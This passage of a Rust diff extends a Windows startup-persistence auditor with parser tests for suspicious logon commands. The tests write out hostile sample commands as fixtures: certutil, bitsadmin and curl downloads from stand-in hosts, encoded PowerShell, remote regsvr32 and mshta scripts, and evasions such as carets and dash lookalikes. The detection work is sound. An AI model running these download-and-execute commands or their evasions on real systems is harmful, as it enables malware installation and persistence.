+            if r == ERROR_MORE_DATA && (cb as usize) > data.len() && (cb as usize) <= MAX_REG_STRING_BYTES {
+                data = vec![0u8; cb as usize];
+                nlen = name.len() as u32;
+                r = unsafe { RegEnumValueW(k, i, name.as_mut_ptr(), &mut nlen, std::ptr::null_mut(), &mut ty, data.as_mut_ptr(), &mut cb) };
+            }
             if r == 259 { break; } // ERROR_NO_MORE_ITEMS
-            if r != 0 { continue; } // too long etc.: skip that one
+            if r == ERROR_MORE_DATA {
+                // Still too big to read: don't drop it silently — name it, flagged.
+                out.push((String::from_utf16_lossy(&name[..(nlen as usize).min(name.len())]),
+                          TOO_LONG.to_string(), 1));
+                continue;
+            }
+            if r != 0 { continue; } // other error: skip that one
             if ty != 1 && ty != 2 { continue; }
             let units: Vec<u16> = data[..cb as usize].chunks_exact(2).map(|c| u16::from_le_bytes([c[0], c[1]])).take_while(|&u| u != 0).collect();
             out.push((String::from_utf16_lossy(&name[..nlen as usize]), String::from_utf16_lossy(&units), ty));
@@ -667,8 +1040,10 @@ mod win {
             let text = if bytes.starts_with(&[0xFF, 0xFE]) {
                 String::from_utf16_lossy(&bytes[2..].chunks_exact(2).map(|c| u16::from_le_bytes([c[0], c[1]])).collect::<Vec<_>>())
             } else { String::from_utf8_lossy(&bytes).to_string() };
-            if let Some(cmd) = task_command(&text) {
-                let name = p.strip_prefix(root).map(|r| format!("\\{}", r.to_string_lossy())).unwrap_or_else(|_| p.to_string_lossy().to_string());
+            let base = p.strip_prefix(root).map(|r| format!("\\{}", r.to_string_lossy())).unwrap_or_else(|_| p.to_string_lossy().to_string());
+            for (idx, cmd) in task_commands(&text).into_iter().enumerate() {
+                // Keep each action's own key (a task can run more than one).
+                let name = if idx == 0 { base.clone() } else { format!("{} #{}", base, idx + 1) };
                 out.push(Entry { loc: Location::Task, name, data: cmd, reg_type: 0, file: None, dll: None });
             }
         }
@@ -878,8 +1253,153 @@ mod tests {
         assert_eq!(p("mshta.exe https://example.test/a.hta").note, Some("a web page or inline script run as a program (mshta)"));
         assert_eq!(p("regsvr32 /s /n /u /i:https://example.test/f.sct scrobj.dll").note, Some("a script fetched from the internet (regsvr32)"));
         let c = p(r#"cmd.exe /c start "" "C:\Users\a\Downloads\drop.exe""#);
-        assert!(c.payload.is_some(), "{c:?}");
+        assert_eq!(c.payload.as_deref(), Some(r"C:\Users\a\Downloads\drop.exe"), "start's title is skipped");
         assert_eq!(p(r#""C:\Program Files\App\app.exe""#).payload, None, "ordinary programs have no payload");
+    }
+
+    #[test]
+    fn windows_download_tools_reveal_what_they_fetch() {
+        let c = p(r"certutil.exe -urlcache -split -f http://203.0.113.7/a.exe %LOCALAPPDATA%\Temp\a.exe");
+        assert_eq!(c.note, Some("a file downloaded at every logon (certutil)"));
+        assert_eq!(c.payload.as_deref(), Some(r"C:\Users\a\AppData\Local\Temp\a.exe"));
+        assert_eq!(c.fetch.as_deref(), Some("203.0.113.7"));
+        let why = interesting(&c, &facts(Some(true), PathClass::System), None);
+        assert!(why.iter().any(|w| w.contains("certutil")) && why.iter().any(|w| w.contains("by address")), "{why:?}");
+        assert_eq!(p(r"certutil -decode C:\Users\a\x.txt C:\Users\a\x.exe").payload.as_deref(), Some(r"C:\Users\a\x.exe"));
+        let b = p(r#"bitsadmin /transfer upd /download /priority high https://cdn.example.test/u.exe "C:\Users\a\AppData\Roaming\u.exe""#);
+        assert_eq!(b.note, Some("a file downloaded at every logon (bitsadmin)"));
+        assert_eq!(b.payload.as_deref(), Some(r"C:\Users\a\AppData\Roaming\u.exe"));
+        assert_eq!(b.fetch.as_deref(), Some("cdn.example.test"));
+        let n = p(r#"bitsadmin /SetNotifyCmdLine upd "C:\Users\a\AppData\Roaming\u.exe" NULL"#);
+        assert_eq!(n.note, Some("a command run when a download finishes (bitsadmin)"));
+        assert_eq!(n.payload.as_deref(), Some(r"C:\Users\a\AppData\Roaming\u.exe"));
+        assert_eq!(p("msiexec /q /i http://198.51.100.2/p.msi").note, Some("an installer fetched from the internet (msiexec)"));
+        assert_eq!(p(r#"msiexec /i "C:\Users\a\Downloads\p.msi""#).payload.as_deref(), Some(r"C:\Users\a\Downloads\p.msi"));
+        let cu = p(r"curl.exe -s -o C:\Users\a\AppData\Local\x.exe https://example.test/x.exe");
+        assert_eq!(cu.payload.as_deref(), Some(r"C:\Users\a\AppData\Local\x.exe"));
+        // Wrapped: the inner program's story is kept.
+        let w = p(r#"cmd /c certutil -urlcache -f http://203.0.113.7/a.exe C:\Users\a\a.exe"#);
+        assert_eq!(w.note, Some("a file downloaded at every logon (certutil)"));
+        assert_eq!(w.fetch.as_deref(), Some("203.0.113.7"));
+        let f = p(r#"forfiles /p C:\Windows\System32 /m notepad.exe /c "C:\Users\a\AppData\Roaming\x.exe""#);
+        assert_eq!(f.payload.as_deref(), Some(r"C:\Users\a\AppData\Roaming\x.exe"));
+        let h = p(r#"conhost.exe --headless powershell -enc SQBFAFgA"#);
+        assert_eq!(h.note, Some("an encoded PowerShell command"));
+        assert!(h.payload.as_deref().map_or(false, |x| x.ends_with("powershell.exe")), "{h:?}");
+        assert_eq!(p(r#"pcalua.exe -a C:\Users\a\Downloads\x.exe"#).payload.as_deref(), Some(r"C:\Users\a\Downloads\x.exe"));
+        assert_eq!(p(r#"wmic process call create "C:\Users\a\x.exe""#).payload.as_deref(), Some(r"C:\Users\a\x.exe"));
+        assert_eq!(p(r#"wmic os get /format:"https://example.test/x.xsl""#).note, Some("a stylesheet script fetched from the internet (wmic)"));
+        assert_eq!(p(r#"C:\Windows\Microsoft.NET\Framework64\v4.0.30319\MSBuild.exe C:\Users\a\p.xml"#).payload.as_deref(), Some(r"C:\Users\a\p.xml"));
+        assert_eq!(p(r#"odbcconf /a {regsvr C:\Users\a\x.dll}"#).payload.as_deref(), Some(r"C:\Users\a\x.dll"));
+        // Ordinary signed programs with ordinary arguments stay quiet.
+        assert!(interesting(&p(r#""C:\Program Files\App\app.exe" --url https://example.test"#), &facts(Some(true), PathClass::ProgramFiles), None).is_empty(),
+            "a URL argument to an ordinary program is its own business");
+        assert_eq!(url_host(r"\\evil.test\share\x.exe").as_deref(), Some("evil.test"));
+        assert_eq!(url_host("http://user@[2001:db8::1]:8080/x").as_deref(), Some("2001:db8::1"));
+    }
+
+    #[test]
+    fn audit_evasions_are_parsed() {
+        // The whole command quoted, cmd /r, carets.
+        for cmd in [r#"cmd /c "certutil -urlcache -f http://203.0.113.7/a.exe C:\Users\a\a.exe""#,
+                    r#"cmd.exe /r certutil -urlcache -f http://203.0.113.7/a.exe C:\Users\a\a.exe"#,
+                    r#"cmd /c c^ertutil -urlcache -f http://203.0.113.7/a.exe C:\Users\a\a.exe"#] {
+            let t = p(cmd);
+            assert_eq!(t.note, Some("a file downloaded at every logon (certutil)"), "{cmd}");
+            assert_eq!(t.fetch.as_deref(), Some("203.0.113.7"), "{cmd}");
+            assert!(t.runner.as_deref().map_or(false, |r| r.ends_with("certutil.exe")), "{cmd}: {t:?}");
+        }
+        // A full path with no extension, and an .exe inside the URL.
+        let t = p(r"%windir%\system32\certutil -urlcache -f http://1.2.3.4/a.exe C:\Users\a\a.exe");
+        assert_eq!(t.exe, r"C:\Windows\system32\certutil.exe");
+        assert_eq!(t.note, Some("a file downloaded at every logon (certutil)"));
+        // A wrapper keeps the program that goes online.
+        let w = p(r"conhost.exe --headless certutil -urlcache -f http://1.2.3.4/a.exe C:\Users\a\a.exe");
+        assert!(w.runner.as_deref().map_or(false, |r| r.ends_with("certutil.exe")), "{w:?}");
+        // start with a title.
+        assert_eq!(p(r#"cmd /c start "Updater" C:\x\evil.exe"#).payload.as_deref(), Some(r"C:\x\evil.exe"));
+        assert_eq!(p(r#"cmd /c start /min "" C:\x\evil.exe"#).payload.as_deref(), Some(r"C:\x\evil.exe"));
+        // curl without a scheme.
+        assert_eq!(p(r"curl -o C:\Users\a\x.exe evil.example/x.exe").fetch.as_deref(), Some("evil.example"));
+        // Ordinary entries are unchanged.
+        assert_eq!(p(r"C:\Program Files\Vendor App\svc.exe -x").exe, r"C:\Program Files\Vendor App\svc.exe");
+    }
+
+    #[test]
+    fn dash_lookalike_switches_are_parsed() {
+        // En-dash, em-dash and horizontal bar: Windows tools take them as '-'.
+        for d in ['\u{2013}', '\u{2014}', '\u{2015}'] {
+            let t = p(&format!(r"certutil.exe {d}urlcache {d}f http://203.0.113.7/a.exe C:\Users\a\a.exe"));
+            assert_eq!(t.note, Some("a file downloaded at every logon (certutil)"), "{d}: {t:?}");
+            assert_eq!(t.payload.as_deref(), Some(r"C:\Users\a\a.exe"), "{d}");
+            assert_eq!(p(&format!(r"certutil {d}decode C:\Users\a\x.txt C:\Users\a\x.exe")).payload.as_deref(),
+                       Some(r"C:\Users\a\x.exe"), "{d}");
+            // A full path with no extension: the switch still marks the end of the program.
+            let u = p(&format!(r"%windir%\system32\certutil {d}urlcache {d}f http://1.2.3.4/a.exe C:\Users\a\a.exe"));
+            assert_eq!(u.exe, r"C:\Windows\system32\certutil.exe", "{d}");
+            assert_eq!(u.note, Some("a file downloaded at every logon (certutil)"), "{d}");
+            let w = p(&format!(r#"cmd /c "certutil {d}urlcache {d}f http://203.0.113.7/a.exe C:\Users\a\a.exe""#));
+            assert_eq!(w.fetch.as_deref(), Some("203.0.113.7"), "{d}: {w:?}");
+            assert_eq!(p(&format!("powershell {d}enc SQBFAFgA")).note, Some("an encoded PowerShell command"), "{d}");
+        }
+        // Non-ASCII across the "\SystemRoot\" prefix length (byte 12) must not panic.
+        assert_eq!(p(r"C:\Users\Zoë\x.exe").exe, r"C:\Users\Zoë\x.exe");
+        // Only at switch position: a dash inside a path is the path's own.
+        assert_eq!(p("rundll32.exe \"C:\\Users\\a\\Dev\u{2013}tools\\x.dll\",Run").payload.as_deref(),
+                   Some("C:\\Users\\a\\Dev\u{2013}tools\\x.dll"));
+    }
+
+    #[test]
+    fn second_audit_p1_gaps_are_parsed() {
+        // #1: cmd /c <wrapper> keeps the inner program's payload, not just the wrapper.
+        let r = p(r"cmd /c rundll32 C:\Users\Public\e.dll,Run");
+        assert_eq!(r.payload.as_deref(), Some(r"C:\Users\Public\e.dll"), "cmd must not collapse to rundll32: {r:?}");
+        assert!(r.runner.as_deref().map_or(false, |x| x.ends_with("rundll32.exe")), "{r:?}");
+        assert_eq!(p(r"cmd /c wscript C:\Users\a\x.vbs").payload.as_deref(), Some(r"C:\Users\a\x.vbs"));
+
+        // #5: a harmless first stage can't hide the download in a later stage.
+        let c = p(r"cmd /c rem & certutil -urlcache -f http://203.0.113.7/a.exe C:\Users\a\a.exe");
+        assert_eq!(c.fetch.as_deref(), Some("203.0.113.7"), "the certutil stage is kept: {c:?}");
+        assert!(p(r"cmd /c echo hi && powershell -enc SQBFAFgA").note.is_some(), "stage after && is parsed");
+
+        // #5: rundll32 proxy-run exports run the NEXT argument; a bare DLL gets a full path.
+        assert_eq!(p(r"rundll32 url.dll,FileProtocolHandler C:\Users\Public\e.exe").payload.as_deref(),
+                   Some(r"C:\Users\Public\e.exe"), "the proxied program, not url.dll");
+        assert_eq!(p(r"rundll32 shell32.dll,Control_RunDLL C:\x\e.cpl").payload.as_deref(), Some(r"C:\x\e.cpl"));
+        assert_eq!(p(r"rundll32 zipfldr.dll,RouteTheCall").payload.as_deref(), Some(r"C:\Windows\System32\zipfldr.dll"),
+                   "a bare DLL with no proxy target is resolved to a full path");
+
+        // #13: regsvr32 -i: and a UNC script; PowerShell switch prefixes and a positional command.
+        assert_eq!(p(r"regsvr32 -s -i:https://example.test/f.sct scrobj.dll").note, Some("a script fetched from the internet (regsvr32)"));
+        assert_eq!(p(r"regsvr32 /s /i:\\host\share\x.sct scrobj.dll").note, Some("a script fetched from the internet (regsvr32)"));
+        assert_eq!(p("powershell -nop -enco SQBFAFgA").note, Some("an encoded PowerShell command"));
+        assert_eq!(p("powershell -wi hidden -nop whatever").note, Some("a hidden PowerShell window"));
+        assert_eq!(p("powershell IEX(New-Object Net.WebClient)").note, Some("an inline PowerShell command"), "positional command");
+        assert_eq!(p(r"powershell -File C:\Users\a\u.ps1").payload.as_deref(), Some(r"C:\Users\a\u.ps1"));
+
+        // #19: a pathologically nested wrapper stops instead of overflowing the stack.
+        let bomb = "cmd /c ".repeat(50) + "certutil -urlcache -f http://1.2.3.4/a.exe a.exe";
+        let _ = p(&bomb); // must return, not abort
+        let deep: String = std::iter::repeat("cmd /c ").take(20).collect();
+        assert_eq!(p(&deep).note, Some("nested too deep"));
+
+        // #20: msiexec /z (DllUnregisterServer), explorer /root,PATH, curl IP:port.
+        assert_eq!(p(r"msiexec /z C:\Users\a\e.dll").payload.as_deref(), Some(r"C:\Users\a\e.dll"));
+        assert_eq!(p(r"explorer.exe /root,C:\x\e.exe").payload.as_deref(), Some(r"C:\x\e.exe"));
+        assert_eq!(p(r"curl 1.2.3.4:8080/a.exe -o C:\Users\a\a.exe").fetch.as_deref(), Some("1.2.3.4"));
+    }
+
+    #[test]
+    fn second_audit_reader_reads_every_exec() {
+        // #14: a task with two actions — the payload is the second, not the first.
+        let xml = r#"<Task><Actions>
+            <Exec><Command>C:\Windows\System32\cmd.exe</Command><Arguments>/c echo hi</Arguments></Exec>
+            <Exec><Command>powershell.exe</Command><Arguments>-enc SQBFAFgA</Arguments></Exec>
+        </Actions></Task>"#;
+        let cmds = task_commands(xml);
+        assert_eq!(cmds.len(), 2, "both actions are read: {cmds:?}");
+        assert!(cmds[1].contains("powershell"), "{cmds:?}");
+        assert_eq!(p(&cmds[1]).note, Some("an encoded PowerShell command"));
     }
 
     #[test]
@@ -895,7 +1415,12 @@ mod tests {
         let t = p(r#""C:\Program Files\SteelSeries\GG\SteelSeriesGG.exe" -auto=true"#);
         assert!(interesting(&t, &facts(Some(true), PathClass::ProgramFiles), None).is_empty());
         let u = p(r#""C:\Users\a\AppData\Local\Programs\app\app.exe""#);
-        assert!(interesting(&u, &facts(Some(true), PathClass::UserPrograms), None).is_empty(), "per-user installs are an install location");
+        // A per-user install can be rewritten by anything you run: a signed one
+        // is noted while it is new here, and quiet once it is long known.
+        let mut per_user = facts(Some(true), PathClass::UserPrograms);
+        assert_eq!(interesting(&u, &per_user, None), vec!["it lives in a per-user install folder".to_string()]);
+        per_user.established = true;
+        assert!(interesting(&u, &per_user, None).is_empty());
         // Defender's service moves inside ProgramData with each platform update: signed and long known.
         let d = p(r#""C:\ProgramData\Microsoft\Windows Defender\Platform\4.18.2-0\MsMpEng.exe""#);
         let mut known = facts(Some(true), PathClass::ProgramData);
@@ -960,7 +1485,7 @@ mod tests {
             let t = parse_command(&e.data, &sys, |n| std::env::var(n).ok());
             let class = crate::core::identity::classify_path(&t.exe, &drive);
             println!("{:<14} {:<40} exe={} [{}] payload={:?} note={:?}", format!("{:?}", e.loc), e.name.chars().take(40).collect::<String>(),
-                     t.exe, class.tag(), t.payload, t.note);
+                     t.exe, class.tag(), t.payload, (t.note, &t.fetch));
         }
         let svcs: Vec<&Entry> = s.entries.iter().filter(|e| e.loc == Location::Service).collect();
         let odd: Vec<&&Entry> = svcs.iter().filter(|e| {
@@ -996,6 +1521,68 @@ mod tests {
         let b2 = Baseline::new(&dir);
         assert!(b2.existed && b2.len() == 5);
         let _ = fs::remove_dir_all(&dir);
+    }
+
+    /// Round 2, N2: after the reader could see more (every task action, long
+    /// Run values and ImagePaths, values too long to read), an existing
+    /// baseline learns those silently once; a genuinely new entry still counts.
+    #[test]
+    fn newly_readable_entries_are_learned_once_after_the_upgrade() {
+        let dir = std::env::temp_dir().join(format!("ts_persist_fmt_{}", std::process::id()));
+        let _ = fs::remove_dir_all(&dir);
+        fs::create_dir_all(&dir).unwrap();
+        // A baseline written before the format was recorded (format 0), elevated view.
+        fs::write(dir.join("persistence.json"),
+            r#"{"entries":{"Task|\\updater":"u.exe","RunUser|a":"a.exe"},"view":1}"#).unwrap();
+        let mut b = Baseline::new(&dir);
+        let long = format!("powershell -enc {}", "A".repeat(5000));
+        let long_svc = format!("cmd /c {} [ServiceDll x.dll]", "B".repeat(2100));
+        let now = vec![
+            e(Location::Task, r"\Updater", "u.exe"),
+            e(Location::Task, r"\Updater #2", "second.exe"),   // second action, now readable
+            e(Location::RunUser, "A", "a.exe"),
+            e(Location::RunUser, "Long", &long),               // over 4 095 characters
+            e(Location::Service, "LongSvc", &long_svc),        // ImagePath over 2 047
+            e(Location::RunUser, "Huge", TOO_LONG),            // over 1 MB
+            e(Location::RunUser, "New", "new.exe"),            // genuinely new
+        ];
+        let fresh = b.apply(&now, 1);
+        assert_eq!(fresh.iter().map(|x| x.name.as_str()).collect::<Vec<_>>(), vec!["New"]);
+        // Once: a later new second action is reported.
+        let mut later = now.clone();
+        later.push(e(Location::Task, r"\Other #2", "evil.exe"));
+        assert_eq!(b.apply(&later, 1).iter().map(|x| x.name.as_str()).collect::<Vec<_>>(), vec![r"\Other #2"]);
+        assert!(Baseline::new(&dir).file.format == BASELINE_FORMAT, "persisted");
+        let _ = fs::remove_dir_all(&dir);
+    }
+
+    /// Round 3, R4: an unelevated run (no tasks read) doesn't mark the new
+    /// format learned; the next elevated run still learns the "#2" actions.
+    #[test]
+    fn an_unelevated_run_doesnt_mark_the_new_format_learned() {
+        let dir = std::env::temp_dir().join(format!("ts_persist_fmt_view_{}", std::process::id()));
+        let _ = fs::remove_dir_all(&dir);
+        fs::create_dir_all(&dir).unwrap();
+        fs::write(dir.join("persistence.json"),
+            r#"{"entries":{"Task|\\updater":"u.exe","RunUser|a":"a.exe"},"view":1}"#).unwrap();
+        let mut b = Baseline::new(&dir);
+        assert!(b.apply(&[e(Location::RunUser, "A", "a.exe")], 0).is_empty(), "unelevated: tasks carried over");
+        assert!(b.file.format < BASELINE_FORMAT, "not learned from a narrower view");
+        let elevated = vec![e(Location::RunUser, "A", "a.exe"), e(Location::Task, r"\Updater", "u.exe"),
+                            e(Location::Task, r"\Updater #2", "second.exe")];
+        assert!(b.apply(&elevated, 1).is_empty(), "the second action, readable only now, is learned silently");
+        assert_eq!(b.file.format, BASELINE_FORMAT);
+        let _ = fs::remove_dir_all(&dir);
+    }
+
+    /// Round 2, N2: a value too long to read gets its own reason and is not
+    /// parsed as a program called "…".
+    #[test]
+    fn a_value_too_long_to_read_has_its_own_reason() {
+        let huge = e(Location::RunUser, "Huge", TOO_LONG);
+        assert_eq!(too_long_note(&huge).as_deref(),
+            Some(format!("Huge: a startup value too long to read ({})", Location::RunUser.label()).as_str()));
+        assert!(too_long_note(&e(Location::RunUser, "A", "a.exe")).is_none());
     }
 
     #[test]
